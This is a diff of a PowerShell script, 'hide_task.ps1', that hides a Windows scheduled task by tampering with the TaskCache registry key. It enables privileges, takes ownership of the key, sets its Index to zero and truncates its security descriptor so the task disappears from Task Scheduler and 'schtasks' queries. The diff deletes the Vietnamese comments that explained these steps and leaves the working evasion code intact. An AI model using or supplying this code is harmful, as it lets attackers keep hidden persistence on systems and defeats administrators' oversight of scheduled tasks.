@@ -1,14 +1,7 @@
-# hide_task.ps1 - an scheduled task bang ky thuat TaskCache:
-#   1. Enable SeTakeOwnershipPrivilege / SeBackupPrivilege / SeRestorePrivilege
-#   2. Lay quyen so huu key TaskCache\Tree\<task>, cap FullControl cho Administrators
-#   3. Dat Index = 0            -> task bien mat khoi taskschd.msc
-#   4. Cat doi gia tri SD       -> schtasks /query bao "ERROR: Access is denied"
-# Chay voi quyen Administrator.
 param([Parameter(Mandatory=$true)][string]$TaskName)
 
 $ErrorActionPreference = "Stop"
 
-# --- enable privileges (AdjustTokenPrivileges) ---
 $sig = @"
 using System;
 using System.Runtime.InteropServices;
@@ -44,7 +37,6 @@ if (-not (Test-Path $path)) {
     exit 1
 }
 
-# --- lay quyen so huu + cap FullControl cho Administrators ---
 $acl = Get-Acl $path
 $admins = New-Object System.Security.Principal.SecurityIdentifier("S-1-5-32-544")
 $acl.SetOwner($admins)
@@ -53,10 +45,8 @@ $rule = New-Object System.Security.AccessControl.RegistryAccessRule(
 $acl.AddAccessRule($rule)
 Set-Acl -Path $path -AclObject $acl
 
-# --- Index = 0 ---
 Set-ItemProperty -Path $path -Name "Index" -Value 0 -Type DWord
 
-# --- cat doi SD (security descriptor) ---
 $sd = (Get-ItemProperty -Path $path -Name "SD").SD
 if ($sd -and $sd.Length -gt 8) {
     $half = $sd[0..([int]($sd.Length / 2) - 1)]
